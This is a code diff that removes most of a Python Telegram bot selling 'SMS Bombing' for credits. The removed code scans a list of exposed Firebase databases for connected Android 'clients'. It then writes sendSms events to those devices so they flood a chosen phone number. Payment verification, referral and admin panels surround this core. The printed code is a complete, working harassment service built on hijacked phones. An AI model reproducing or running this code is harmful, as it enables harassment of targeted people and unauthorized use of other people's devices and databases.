-        if r.status_code != 200:
-            return "dead", 0, 0, 0
-        data = r.json()
-        if not isinstance(data, dict):
-            return "empty", 0, 0, 0
-        total = len(data.keys())
-        online = offline = 0
-        for dev_id in list(data.keys())[:20]:
-            try:
-                r2 = requests.get(url.rstrip("/") + f"/clients/{dev_id}.json", timeout=FIREBASE_HEALTH_TIMEOUT)
-                if r2.status_code == 200:
-                    dd = r2.json()
-                    if isinstance(dd, dict):
-                        if dd.get("isOnline") or dd.get("online") or dd.get("connected"):
-                            online += 1
-                        else:
-                            offline += 1
-            except Exception:
-                pass
-        if online > 0:
-            return "live", online, offline, total
-        elif offline > 0:
-            return "offline", online, offline, total
-        return "empty", 0, 0, total
-    except Exception:
-        return "dead", 0, 0, 0
-
-def update_firebase_scan_result(url, status, online, offline, total):
-    conn = db()
-    c = conn.cursor()
-    c.execute("""UPDATE firebase_urls SET status=?, online_devices=?, offline_devices=?, total_devices=?, last_checked=?
-                 WHERE url=?""",
-              (status, online, offline, total, _now(), url))
-    if status == "dead":
-        c.execute("UPDATE firebase_urls SET fail_count = fail_count + 1 WHERE url=?", (url,))
-    else:
-        c.execute("UPDATE firebase_urls SET fail_count = 0 WHERE url=?", (url,))
-    conn.commit()
-    conn.close()
-
-def delete_dead_firebase_urls():
-    """Delete URLs that failed 2 consecutive scans"""
-    conn = db()
-    c = conn.cursor()
-    c.execute("SELECT url, fail_count FROM firebase_urls WHERE fail_count >= 2")
-    rows = c.fetchall()
-    deleted = []
-    for r in rows:
-        c.execute("DELETE FROM firebase_urls WHERE url=?", (r["url"],))
-        deleted.append(r["url"])
-    conn.commit()
-    conn.close()
-    return deleted
-
-async def firebase_scan_worker(app):
-    """Scan all firebase URLs, delete dead ones"""
-    while True:
-        try:
-            urls = get_all_firebase_urls()
-            if not urls:
-                await asyncio.sleep(60)
-                continue
-            log.info(f"[fb-scan] scanning {len(urls)} URLs")
-            loop = asyncio.get_event_loop()
-            for row in urls:
-                url = row["url"]
-                try:
-                    status, online, offline, total = await loop.run_in_executor(None, scan_firebase_url, url)
-                    update_firebase_scan_result(url, status, online, offline, total)
-                except Exception as e:
-                    log.warning(f"[fb-scan] {url}: {e}")
-            deleted = delete_dead_firebase_urls()
-            if deleted:
-                log.info(f"[fb-scan] auto-removed {len(deleted)} dead URLs")
-                try:
-                    await app.bot.send_message(
-                        OWNER_ID,
-                        f"🧹 <b>Auto-removed {len(deleted)} dead Firebase URLs</b>",
-                        parse_mode="HTML")
-                except Exception:
-                    pass
-            log.info(f"[fb-scan] done")
-        except Exception as e:
-            log.error(f"[fb-scan] worker error: {e}")
-        await asyncio.sleep(FIREBASE_SCAN_INTERVAL)
-
-def get_online_firebase_urls():
-    conn = db()
-    c = conn.cursor()
-    c.execute("SELECT url FROM firebase_urls WHERE status='live' OR status='offline'")
-    rows = [r["url"] for r in c.fetchall()]
-    conn.close()
-    return rows
-
-# ============================================================
-# FIREBASE DISPATCHER
-# ============================================================
-class FirebaseDispatcher:
-    async def scan(self):
-        urls = get_online_firebase_urls()
-        return {"urls": len(urls)}
-
-    async def deliver(self, target, message, requested, on_progress=None):
-        urls = get_online_firebase_urls()
-        if not urls:
-            return 0
-        delivered = 0
-        loop = asyncio.get_event_loop()
-        for url in urls:
-            if delivered >= requested:
-                break
-            try:
-                r = await loop.run_in_executor(
-                    None,
-                    lambda u=url: requests.get(u + "/clients.json?shallow=true", timeout=8)
-                )
-                if r.status_code != 200:
-                    continue
-                data = r.json()
-                if not isinstance(data, dict):
-                    continue
-                for dev_id in list(data.keys())[:10]:
-                    if delivered >= requested:
-                        break
-                    try:
-                        url2 = url.rstrip("/") + f"/clients/{dev_id}/webhookEvent/sendSms.json"
-                        payload = {
-                            "from": 0, "to": str(target), "message": message,
-                            "simSlot": 0, "isSended": False,
-                            "timestamp": int(time.time() * 1000)
-                        }
-                        await loop.run_in_executor(
-                            None,
-                            lambda u=url2, p=payload: requests.put(u, json=p, timeout=8)
-                        )
-                        delivered += 1
-                        if on_progress:
-                            await on_progress(delivered, requested)
-                    except Exception:
-                        pass
-            except Exception:
-                pass
-        return delivered
-
-firebase_dispatcher = FirebaseDispatcher()
-
-# ============================================================
-# UTR AUTO-VERIFY
-# ============================================================
-def verify_utr_api(utr, amount):
-    try:
-        r = requests.get(UTP_API_URL, params={"utr": utr, "amount": amount}, timeout=20)
-        return r.json()
-    except Exception as e:
-        return {"status": "error", "message": f"API error: {str(e)[:60]}", "utr": utr}
-
-# ============================================================
-# FORCE JOIN
-# ============================================================
-def get_force_channels():
-    conn = db()
-    c = conn.cursor()
-    c.execute("SELECT * FROM force_channels WHERE active=1 ORDER BY id")
-    rows = [dict(r) for r in c.fetchall()]
-    conn.close()
-    return rows
-
-def add_force_channel(channel_id, channel_link, title, added_by):
-    conn = db()
-    c = conn.cursor()
-    c.execute("INSERT OR REPLACE INTO force_channels (channel_id, channel_link, title, active, added_at, added_by) VALUES (?,?,?,1,?,?)",
-              (channel_id, channel_link, title, _now(), added_by))
-    conn.commit()
-    conn.close()
-
-def remove_force_channel(channel_id):
-    conn = db()
-    c = conn.cursor()
-    c.execute("DELETE FROM force_channels WHERE channel_id=?", (channel_id,))
-    conn.commit()
-    conn.close()
-
-async def check_force_join(ctx, uid):
-    channels = get_force_channels()
+# ================== FORCE JOIN HELPERS ==================
+async def check_force_join(bot: Bot, uid: int, d: dict) -> list:
+    fj = d.get("force_join", {})
+    if not fj.get("enabled"):
+        return []
+    channels = fj.get("channels", [])
     if not channels:
-        return True
-    if uid == OWNER_ID:
-        return True
-    missing = []
+        return []
+
+    not_joined = []
     for ch in channels:
+        chat_id = ch.get("chat_id")
         try:
-            member = await ctx.bot.get_chat_member(int(ch["channel_id"]), uid)
-            if member.status not in ("member", "administrator", "creator"):
-                missing.append(ch)
-        except Exception:
-            missing.append(ch)
-    return len(missing) == 0, missing
-
-def force_join_kb(missing):
-    kb = []
-    for ch in missing:
-        kb.append([InlineKeyboardButton(f"📢 Join {ch.get('title') or ch['channel_id']}", url=ch["channel_link"])])
-    kb.append([InlineKeyboardButton("✅ I Joined", callback_data="check_join")])
-    return InlineKeyboardMarkup(kb)
-
-# ============================================================
-# KEYBOARDS
-# ============================================================
-def B(t, d):
-    return InlineKeyboardButton(t, callback_data=d)
-
-def main_menu(uid):
-    kb = [
-        [B("💣 SMS Bombing", "nav_bomb"), B("📜 My History", "nav_history")],
-        [B("💳 Add Credit", "nav_credit"), B("👤 My Profile", "nav_profile")],
-        [B("🔗 Referral", "nav_referral"), B("📖 Guide", "nav_guide")],
-        [B("💳 My Payments", "nav_mypayments"), B("❓ Help", "nav_help")],
-    ]
-    if is_admin(uid):
-        kb.insert(0, [B("🛠️ ADMIN PANEL", "nav_admin")])
-    return InlineKeyboardMarkup(kb)
-
-def admin_kb():
-    return InlineKeyboardMarkup([
-        [B("📊 System Stats", "adm_stats"), B("👥 Users", "adm_users")],
-        [B("💰 Give Credits", "adm_give"), B("💳 Deduct Credits", "adm_deduct")],
-        [B("📦 Plans", "adm_plans"), B("➕ Add Plan", "adm_add_plan")],
-        [B("💳 Pending Payments", "adm_payments"), B("📢 Broadcast", "adm_broadcast")],
-        [B("🔥 Firebase URLs", "adm_firebase"), B("➕ Add Firebase URL", "adm_add_fb")],
-        [B("📤 Bulk Add Firebase", "adm_bulk_fb"), B("🧹 Remove Dead", "adm_clean_fb")],
-        [B("🔗 Force Join", "adm_forcejoin"), B("➕ Add Force Join", "adm_add_fj")],
-        [B("🚫 Ban User", "adm_ban"), B("✅ Unban User", "adm_unban")],
-        [B("⚙️ Set UPI ID", "adm_upi"), B("💾 Export", "adm_export")],
-        [B("⬅️ Back", "nav_main")],
-    ])
-
-def plans_menu():
-    plans = load_plans(True)
-    kb = [[B(f"💳 {p['name']} — ₹{p['price_inr']} ({p['credits']}c)", f"plan_{p['pid']}")] for p in plans]
-    kb.append([B("⬅️ Back", "nav_main")])
-    return InlineKeyboardMarkup(kb)
-
-def plan_buy_menu(pid):
-    return InlineKeyboardMarkup([
-        [B("✅ I Have Paid — Send UTR", f"pay_utr_{pid}")],
-        [B("⬅️ Back", "nav_credit")],
-    ])
-
-def cancel_menu():
-    return InlineKeyboardMarkup([[B("❌ Cancel", "nav_main")]])
-
-# ============================================================
-# HANDLERS
-# ============================================================
-pending = {}
-BOT_APP = None
-_bg_tasks = []
-
-async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    upsert_user(update.effective_user)
-    uid = update.effective_user.id
-    if is_blocked(uid):
-        await update.message.reply_text("🚫 You are blocked.")
-        return
-    # Force join check
-    res = await check_force_join(ctx, uid)
-    if res is not True:
-        ok, missing = res
-        if not ok:
-            await update.message.reply_text(
-                "🔒 <b>Channel join required</b>\n\nSab channels join karo, phir 'I Joined' dabao.",
-                parse_mode="HTML",
-                reply_markup=force_join_kb(missing))
-            return
-    u = get_user(uid)
-    caption = (
-        f"💀 <b>{BOT_NAME}</b>\n\n"
-        f"👤 <b>{u.get('first_name','User')}</b> (@{u.get('username','—')})\n"
-        f"🆔 <code>{uid}</code>\n"
-        f"💰 Credits: <b>{u.get('credits',0)}</b>\n"
-        f"📩 Total SMS: <b>{u.get('total_sms',0)}</b>\n"
-        f"👑 Owner: {OWNER_USERNAME}"
-    )
-    await update.message.reply_text(caption, parse_mode="HTML", reply_markup=main_menu(uid))
-
-async def cmd_admin(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if not is_admin(update.effective_user.id):
-        await update.message.reply_text("🚫 Admin only.")
-        return
-    await update.message.reply_text("🛠️ <b>ADMIN CONTROL CENTER</b>", parse_mode="HTML", reply_markup=admin_kb())
-
-async def on_button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    await q.answer()
-    data = q.data
-    uid = q.from_user.id
-    if is_blocked(uid):
-        await q.edit_message_text("🚫 Blocked.")
-        return
-
-    if data == "check_join":
-        res = await check_force_join(ctx, uid)
-        if res is True:
-            await q.edit_message_text("✅ Joined. /start dabao.")
-        else:
-            ok, missing = res
-            if not ok:
-                await q.edit_message_text(
-                    "❌ Abhi bhi join nahi kiya:\n" + "\n".join(f"• {m['title'] or m['channel_id']}" for m in missing),
-                    parse_mode="HTML",
-                    reply_markup=force_join_kb(missing))
-            else:
-                await q.edit_message_text("✅ Joined. /start dabao.")
-        return
-
-    if data == "nav_main":
-        u = get_user(uid)
-        await q.edit_message_text(
-            f"💀 <b>{BOT_NAME}</b>\n\n💰 Credits: <b>{u.get('credits',0)}</b>",
-            parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    if data == "nav_help":
-        await q.edit_message_text(
-            "❓ <b>Help</b>\n\n• SMS Bombing\n• Add Credit — UTR auto-verify\n• Referral",
-            parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    if data == "nav_guide":
-        await q.edit_message_text(
-            "📖 <b>User Guide</b>\n\n1. Buy credits via UTR\n2. Start bombing\n3. Credits deduct automatically",
-            parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    if data == "nav_profile":
-        u = get_user(uid)
-        await q.edit_message_text(
-            f"👤 <b>Profile</b>\n\n🆔 <code>{uid}</code>\n👤 @{u.get('username','—')}\n"
-            f"💰 Credits: <b>{u.get('credits',0)}</b>\n📩 Total SMS: {u.get('total_sms',0)}\n"
-            f"💵 Total spent: ₹{u.get('total_spent_inr',0)}",
-            parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    if data == "nav_referral":
-        link = f"https://t.me/{ctx.bot.username}?start=ref_{uid}"
-        await q.edit_message_text(
-            f"🔗 <b>Referral</b>\n\n<code>{link}</code>\n\n+{REFERRAL_CREDITS} credits per referral",
-            parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    if data == "nav_history":
-        conn = db()
-        c = conn.cursor()
-        c.execute("SELECT target_number, requested, delivered, status, started_at FROM sessions WHERE user_id=? ORDER BY id DESC LIMIT 10", (uid,))
-        rows = c.fetchall()
-        conn.close()
-        if not rows:
-            await q.edit_message_text("📜 No history yet.", reply_markup=main_menu(uid))
-            return
-        text = "📜 <b>History</b>\n\n"
-        for r in rows:
-            text += f"• {r['target_number']} — {r['delivered']}/{r['requested']} — {r['status']}\n"
-        await q.edit_message_text(text, parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    if data == "nav_mypayments":
-        conn = db()
-        c = conn.cursor()
-        c.execute("SELECT amount_inr, utr_number, status, created_at FROM payments WHERE user_id=? ORDER BY id DESC LIMIT 10", (uid,))
-        rows = c.fetchall()
-        conn.close()
-        if not rows:
-            await q.edit_message_text("💳 No payments.", reply_markup=main_menu(uid))
-            return
-        text = "💳 <b>My Payments</b>\n\n"
-        for r in rows:
-            text += f"• ₹{r['amount_inr']} — {r['utr_number']} — {r['status']}\n"
-        await q.edit_message_text(text, parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    if data == "nav_credit":
-        plans = load_plans(True)
-        if not plans:
-            await q.edit_message_text("💳 No plans. Contact admin.", reply_markup=main_menu(uid))
-            return
-        await q.edit_message_text("💳 <b>Buy Credits</b>\n\nSelect a plan:", parse_mode="HTML", reply_markup=plans_menu())
-        return
-
-    if data.startswith("plan_"):
-        pid = int(data.split("_")[1])
-        p = get_plan(pid)
-        if not p:
-            await q.edit_message_text("❌ Plan not found.", reply_markup=main_menu(uid))
-            return
-        text = f"💳 <b>{p['name']}</b>\n\n💰 ₹{p['price_inr']}\n🎁 {p['credits']} credits\n\n"
-        if p.get("qr_url"):
-            text += f"📸 <a href='{p['qr_url']}'>View QR</a>\n\n"
-        text += "Payment ke baad UTR bhejo."
-        await q.edit_message_text(text, parse_mode="HTML", reply_markup=plan_buy_menu(pid))
-        return
-
-    if data.startswith("pay_utr_"):
-        pid = int(data.split("_")[2])
-        pending[uid] = {"step": "utr", "plan_id": pid}
-        await q.edit_message_text("📝 <b>Send UTR</b>\n\nUTR/Reference number:", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "nav_bomb":
-        u = get_user(uid)
-        if u.get("credits", 0) <= 0:
-            await q.edit_message_text("❌ <b>No credits!</b>", parse_mode="HTML",
-                reply_markup=InlineKeyboardMarkup([[B("💳 Add Credit", "nav_credit")], [B("⬅️ Back", "nav_main")]]))
-            return
-        pending[uid] = {"step": "bomb_target"}
-        await q.edit_message_text("💣 <b>SMS Bombing — Step 1/3</b>\n\nTarget number (10 digits):", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    # ---------- ADMIN ----------
-    if data == "nav_admin":
-        if not is_admin(uid):
-            await q.edit_message_text("🚫 Admin only.", reply_markup=main_menu(uid))
-            return
-        await q.edit_message_text("🛠️ <b>ADMIN CONTROL CENTER</b>", parse_mode="HTML", reply_markup=admin_kb())
-        return
-
-    if data == "adm_stats":
-        conn = db()
-        c = conn.cursor()
-        c.execute("SELECT COUNT(*) FROM users"); uc = c.fetchone()[0]
-        c.execute("SELECT COUNT(*) FROM payments WHERE status='CONFIRMED'"); pc = c.fetchone()[0]
-        c.execute("SELECT COALESCE(SUM(amount_inr),0) FROM payments WHERE status='CONFIRMED'"); rev = c.fetchone()[0]
-        c.execute("SELECT COUNT(*) FROM sessions"); sc = c.fetchone()[0]
-        c.execute("SELECT COUNT(*) FROM firebase_urls"); fbc = c.fetchone()[0]
-        c.execute("SELECT COUNT(*) FROM firebase_urls WHERE status='live'"); fbl = c.fetchone()[0]
-        conn.close()
-        await q.edit_message_text(
-            f"📊 <b>Statistics</b>\n\n👥 Users: {uc}\n💣 Sessions: {sc}\n💳 Payments: {pc}\n💵 Revenue: ₹{rev}\n"
-            f"🔥 Firebase: {fbl}/{fbc} live",
-            parse_mode="HTML", reply_markup=admin_kb())
-        return
-
-    if data == "adm_users":
-        conn = db()
-        c = conn.cursor()
-        c.execute("SELECT * FROM users ORDER BY user_id DESC LIMIT 30")
-        rows = c.fetchall()
-        conn.close()
-        text = "👥 <b>Users</b>\n\n"
-        for u in rows:
-            text += f"• <code>{u['user_id']}</code> @{u.get('username','—')} — 💰 {u['credits']}\n"
-        await q.edit_message_text(text[:4000], parse_mode="HTML", reply_markup=admin_kb())
-        return
-
-    if data == "adm_give":
-        pending[uid] = {"step": "adm_give"}
-        await q.edit_message_text("💰 <b>Give Credits</b>\n\nFormat: <code>user_id | amount</code>", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_deduct":
-        pending[uid] = {"step": "adm_deduct"}
-        await q.edit_message_text("💳 <b>Deduct Credits</b>\n\nFormat: <code>user_id | amount</code>", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_plans":
-        plans = load_plans(False)
-        if not plans:
-            await q.edit_message_text("📦 No plans.", reply_markup=admin_kb())
-            return
-        text = "📦 <b>Plans</b>\n\n"
-        for p in plans:
-            text += f"• #{p['pid']} {p['name']} — ₹{p['price_inr']} · {p['credits']}c\n"
-        kb = [[B(f"🗑 Remove {p['name']}", f"adm_del_plan_{p['pid']}")] for p in plans]
-        kb.append([B("⬅️ Back", "nav_admin")])
-        await q.edit_message_text(text, parse_mode="HTML", reply_markup=InlineKeyboardMarkup(kb))
-        return
-
-    if data == "adm_add_plan":
-        pending[uid] = {"step": "plan_name"}
-        await q.edit_message_text("➕ <b>Add Plan — Step 1/4</b>\n\nPlan name:", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data.startswith("adm_del_plan_"):
-        pid = int(data.split("_")[3])
-        conn = db(); c = conn.cursor()
-        c.execute("UPDATE plans SET active=0 WHERE pid=?", (pid,))
-        conn.commit(); conn.close()
-        await q.edit_message_text(f"✅ Plan #{pid} removed.", reply_markup=admin_kb())
-        return
-
-    if data == "adm_payments":
-        conn = db(); c = conn.cursor()
-        c.execute("SELECT * FROM payments ORDER BY id DESC LIMIT 20")
-        rows = c.fetchall(); conn.close()
-        if not rows:
-            await q.edit_message_text("💳 No payments.", reply_markup=admin_kb())
-            return
-        text = "💳 <b>Payments</b>\n\n"
-        for p in rows:
-            text += f"• #{p['id']} — {p['utr_number']} — ₹{p['amount_inr']} — <b>{p['status']}</b>\n"
-        await q.edit_message_text(text, parse_mode="HTML", reply_markup=admin_kb())
-        return
-
-    # ---------- FIREBASE MGMT ----------
-    if data == "adm_firebase":
-        urls = get_all_firebase_urls()
-        if not urls:
-            await q.edit_message_text("🔥 No Firebase URLs. Add one.", reply_markup=admin_kb())
-            return
-        text = f"🔥 <b>Firebase URLs ({len(urls)})</b>\n\n"
-        for u in urls[:20]:
-            icon = "✅" if u["status"] == "live" else "⚠️" if u["status"] == "offline" else "❌"
-            text += f"{icon} <code>{u['url'][:40]}</code> — {u['online_devices']}/{u['total_devices']}\n"
-        kb = [[B(f"🗑 Remove", f"adm_del_fb_{u['id']}")] for u in urls[:10]]
-        kb.append([B("⬅️ Back", "nav_admin")])
-        await q.edit_message_text(text[:4000], parse_mode="HTML", reply_markup=InlineKeyboardMarkup(kb))
-        return
-
-    if data == "adm_add_fb":
-        pending[uid] = {"step": "fb_url"}
-        await q.edit_message_text("🔥 <b>Add Firebase URL</b>\n\nURL bhejo:", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_bulk_fb":
-        pending[uid] = {"step": "fb_bulk"}
-        await q.edit_message_text(
-            "📤 <b>Bulk Add Firebase URLs</b>\n\nHar line pe ek URL bhejo:",
-            parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_clean_fb":
-        deleted = delete_dead_firebase_urls()
-        if deleted:
-            await q.edit_message_text(f"🧹 Removed {len(deleted)} dead URLs.", reply_markup=admin_kb())
-        else:
-            await q.edit_message_text("✅ No dead URLs to remove.", reply_markup=admin_kb())
-        return
-
-    if data.startswith("adm_del_fb_"):
-        fid = int(data.split("_")[3])
-        conn = db(); c = conn.cursor()
-        c.execute("DELETE FROM firebase_urls WHERE id=?", (fid,))
-        conn.commit(); conn.close()
-        await q.edit_message_text("✅ Removed.", reply_markup=admin_kb())
-        return
-
-    # ---------- FORCE JOIN MGMT ----------
-    if data == "adm_forcejoin":
-        chans = get_force_channels()
-        if not chans:
-            await q.edit_message_text("🔗 No force-join channels.", reply_markup=admin_kb())
-            return
-        text = f"🔗 <b>Force Join Channels ({len(chans)})</b>\n\n"
-        for ch in chans:
-            text += f"• {ch['title'] or ch['channel_id']} — {ch['channel_link']}\n"
-        kb = [[B(f"🗑 Remove {ch['channel_id']}", f"adm_del_fj_{ch['channel_id']}")] for ch in chans]
-        kb.append([B("⬅️ Back", "nav_admin")])
-        await q.edit_message_text(text, parse_mode="HTML", reply_markup=InlineKeyboardMarkup(kb))
-        return
-
-    if data == "adm_add_fj":
-        pending[uid] = {"step": "fj_channel_id"}
-        await q.edit_message_text("🔗 <b>Add Force Join — Step 1/3</b>\n\nChannel ID (e.g. -1001234567890):", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data.startswith("adm_del_fj_"):
-        cid = data.split("_", 3)[3]
-        remove_force_channel(cid)
-        await q.edit_message_text("✅ Removed.", reply_markup=admin_kb())
-        return
-
-    if data == "adm_ban":
-        pending[uid] = {"step": "adm_ban"}
-        await q.edit_message_text("🚫 <b>Ban User</b>\n\nUser ID:", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_unban":
-        pending[uid] = {"step": "adm_unban"}
-        await q.edit_message_text("✅ <b>Unban User</b>\n\nUser ID:", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_upi":
-        pending[uid] = {"step": "adm_upi"}
-        await q.edit_message_text(f"⚙️ <b>Set UPI</b>\n\nCurrent: {get_setting('upi_id') or 'Not set'}\n\nNew UPI:", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_broadcast":
-        pending[uid] = {"step": "adm_broadcast"}
-        await q.edit_message_text("📢 <b>Broadcast</b>\n\nMessage:", parse_mode="HTML", reply_markup=cancel_menu())
-        return
-
-    if data == "adm_export":
-        conn = db(); c = conn.cursor()
-        c.execute("SELECT * FROM users"); urows = c.fetchall()
-        c.execute("SELECT * FROM payments"); prows = c.fetchall()
-        c.execute("SELECT * FROM firebase_urls"); frows = c.fetchall()
-        conn.close()
-        buf = io.StringIO()
-        w = csv.writer(buf)
-        w.writerow(["type","user_id","username","credits","amount_inr","utr","status"])
-        for u in urows:
-            w.writerow(["user", u["user_id"], u.get("username",""), u["credits"], "", "", ""])
-        for p in prows:
-            w.writerow(["payment", p["user_id"], "", "", p["amount_inr"], p["utr_number"], p["status"]])
-        for f in frows:
-            w.writerow(["firebase", "", "", "", "", f["url"], f["status"]])
-        buf.seek(0)
-        fb = io.BytesIO(buf.getvalue().encode())
-        fb.name = f"export_{datetime.now().strftime('%Y%m%d_%H%M')}.csv"
-        await q.message.reply_document(fb, caption="💾 Export")
-        await q.edit_message_text("✅ Exported.", reply_markup=admin_kb())
-        return
-
-async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    upsert_user(update.effective_user)
-    if is_blocked(uid):
-        return
-    st = pending.get(uid)
-    text = (update.message.text or "").strip()
-    if not st:
-        await update.message.reply_text("Use /start.", reply_markup=main_menu(uid))
-        return
-
-    # ---------- UTR ----------
-    if st["step"] == "utr":
-        utr = text
-        pid = st["plan_id"]
-        plan = get_plan(pid)
-        pending.pop(uid, None)
-        if not plan:
-            await update.message.reply_text("❌ Plan missing.")
-            return
-        conn = db(); c = conn.cursor()
-        c.execute("SELECT 1 FROM used_utrs WHERE utr=?", (utr,))
-        if c.fetchone():
-            conn.close()
-            await update.message.reply_text(f"❌ <b>UTR already used</b>\n\n<code>{utr}</code>", parse_mode="HTML", reply_markup=main_menu(uid))
-            return
-        conn.close()
-        msg = await update.message.reply_text("🔍 Verifying UTR...")
-        res = verify_utr_api(utr, plan["price_inr"])
-        if res.get("status") == "success":
-            amount = res.get("amount", plan["price_inr"])
-            conn = db(); c = conn.cursor()
-            c.execute("INSERT OR IGNORE INTO used_utrs (utr, uid, amount, used_at) VALUES (?,?,?,?)",
-                      (utr, str(uid), amount, _now()))
-            c.execute("""INSERT INTO payments (user_id, username, first_name, amount_inr, credits_awarded, utr_number, status, created_at, confirmed_at)
-                         VALUES (?,?,?,?,?,?,'CONFIRMED',?,?)""",
-                      (uid, update.effective_user.username, update.effective_user.first_name,
-                       plan["price_inr"], plan["credits"], utr, _now(), _now()))
-            c.execute("UPDATE users SET credits = credits + ?, total_spent_inr = total_spent_inr + ? WHERE user_id=?",
-                      (plan["credits"], plan["price_inr"], uid))
-            conn.commit(); conn.close()
-            await msg.edit_text(
-                f"✅ <b>Payment verified!</b>\n\n💰 ₹{amount} received\n🎁 +{plan['credits']} credits\n🔖 UTR: <code>{utr}</code>",
-                parse_mode="HTML", reply_markup=main_menu(uid))
-        else:
-            err = res.get("message", "Payment not found")
-            await msg.edit_text(f"❌ <b>Verification failed</b>\n\n{err}\n\nUTR: <code>{utr}</code>", parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    # ---------- BOMBING ----------
-    if st["step"] == "bomb_target":
-        if not (len(text) == 10 and text.isdigit() and text[0] in "6789"):
-            await update.message.reply_text("❌ 10 digits, starting 6-9.")
-            return
-        st["target"] = text; st["step"] = "bomb_qty"
-        await update.message.reply_text("📊 Quantity:", reply_markup=cancel_menu())
-        return
-
-    if st["step"] == "bomb_qty":
-        try: qty = int(text)
-        except ValueError: await update.message.reply_text("❌ Number bhejo."); return
-        if qty < 1: await update.message.reply_text("❌ 1+"); return
-        u = get_user(uid)
-        if qty > u.get("credits", 0):
-            await update.message.reply_text(f"❌ Not enough credits ({u.get('credits',0)}).")
-            return
-        target = st["target"]; pending.pop(uid, None)
-        msg = await update.message.reply_text("💣 Bombing started...")
-        sid = create_session(uid, target, "custom bomb", qty)
-        async def progress(delivered, total):
-            try:
-                await msg.edit_text(f"💣 Bombing... {delivered}/{total}", parse_mode="HTML")
-            except Exception: pass
-        delivered = await firebase_dispatcher.deliver(target, "Hi", qty, on_progress=progress)
-        finalize_session(sid, delivered)
-        await msg.edit_text(f"✅ <b>Bombing complete</b>\n\n🎯 {target}\n📊 Sent: <b>{delivered}/{qty}</b>",
-                            parse_mode="HTML", reply_markup=main_menu(uid))
-        return
-
-    # ---------- FIREBASE ADD ----------
-    if st["step"] == "fb_url":
-        pending.pop(uid, None)
-        add_firebase_url(text, uid)
-        await update.message.reply_text("✅ Firebase URL added.", reply_markup=admin_kb())
-        return
-
-    if st["step"] == "fb_bulk":
-        pending.pop(uid, None)
-        lines = [l.strip() for l in text.splitlines() if l.strip()]
-        added = 0
-        for line in lines:
-            if line.startswith("http") or "." in line:
-                add_firebase_url(line, uid)
-                added += 1
-        await update.message.reply_text(f"✅ Added {added} Firebase URLs.", reply_markup=admin_kb())
-        return
-
-    # ---------- FORCE JOIN ADD ----------
-    if st["step"] == "fj_channel_id":
-        st["fj_id"] = text; st["step"] = "fj_link"
-        await update.message.reply_text("🔗 Channel link (t.me/...):", reply_markup=cancel_menu())
-        return
-
-    if st["step"] == "fj_link":
-        st["fj_link"] = text if text.startswith("http") else "https://" + text
-        st["step"] = "fj_title"
-        await update.message.reply_text("📝 Channel title (optional — /skip):", reply_markup=cancel_menu())
-        return
-
-    if st["step"] == "fj_title":
-        title = "" if text.lower() == "/skip" else text
-        pending.pop(uid, None)
-        add_force_channel(st["fj_id"], st["fj_link"], title, uid)
-        await update.message.reply_text("✅ Force join channel added.", reply_markup=admin_kb())
-        return
-
-    # ---------- PLAN ADD ----------
-    if st["step"] == "plan_name":
-        st["name"] = text; st["step"] = "plan_qr"
-        await update.message.reply_text("📸 QR URL:", reply_markup=cancel_menu())
-        return
-    if st["step"] == "plan_qr":
-        st["qr"] = text; st["step"] = "plan_price"
-        await update.message.reply_text("💰 Price (₹):", reply_markup=cancel_menu())
-        return
-    if st["step"] == "plan_price":
-        try: st["price"] = int(text)
-        except ValueError: await update.message.reply_text("❌ Number."); return
-        st["step"] = "plan_credits"
-        await update.message.reply_text("🎁 Credits:", reply_markup=cancel_menu())
-        return
-    if st["step"] == "plan_credits":
-        try: credits = int(text)
-        except ValueError: await update.message.reply_text("❌ Number."); return
-        pending.pop(uid, None)
-        conn = db(); c = conn.cursor()
-        c.execute("INSERT INTO plans (name, qr_url, price_inr, credits, active, created_at) VALUES (?,?,?,?,1,?)",
-                  (st["name"], st["qr"], st["price"], credits, _now()))
-        conn.commit(); conn.close()
-        await update.message.reply_text(f"✅ Plan added: <b>{st['name']}</b>", parse_mode="HTML", reply_markup=admin_kb())
-        return
-
-    # ---------- ADMIN TEXT ----------
-    if st["step"] == "adm_give":
-        p = [x.strip() for x in text.split("|")]
-        if len(p) != 2: await update.message.reply_text("❌ user_id | amount"); return
-        pending.pop(uid, None)
-        new = add_credits(int(p[0]), int(p[1]))
-        await update.message.reply_text(f"✅ +{p[1]} → {p[0]} (now {new})", reply_markup=admin_kb())
-        return
-    if st["step"] == "adm_deduct":
-        p = [x.strip() for x in text.split("|")]
-        if len(p) != 2: await update.message.reply_text("❌ user_id | amount"); return
-        pending.pop(uid, None)
-        new = add_credits(int(p[0]), -int(p[1]))
-        await update.message.reply_text(f"✅ -{p[1]} → {p[0]} (now {new})", reply_markup=admin_kb())
-        return
-    if st["step"] == "adm_ban":
-        pending.pop(uid, None)
-        conn = db(); c = conn.cursor()
-        c.execute("UPDATE users SET is_blocked=1 WHERE user_id=?", (int(text),))
-        conn.commit(); conn.close()
-        await update.message.reply_text(f"🚫 Banned {text}.", reply_markup=admin_kb())
-        return
-    if st["step"] == "adm_unban":
-        pending.pop(uid, None)
-        conn = db(); c = conn.cursor()
-        c.execute("UPDATE users SET is_blocked=0 WHERE user_id=?", (int(text),))
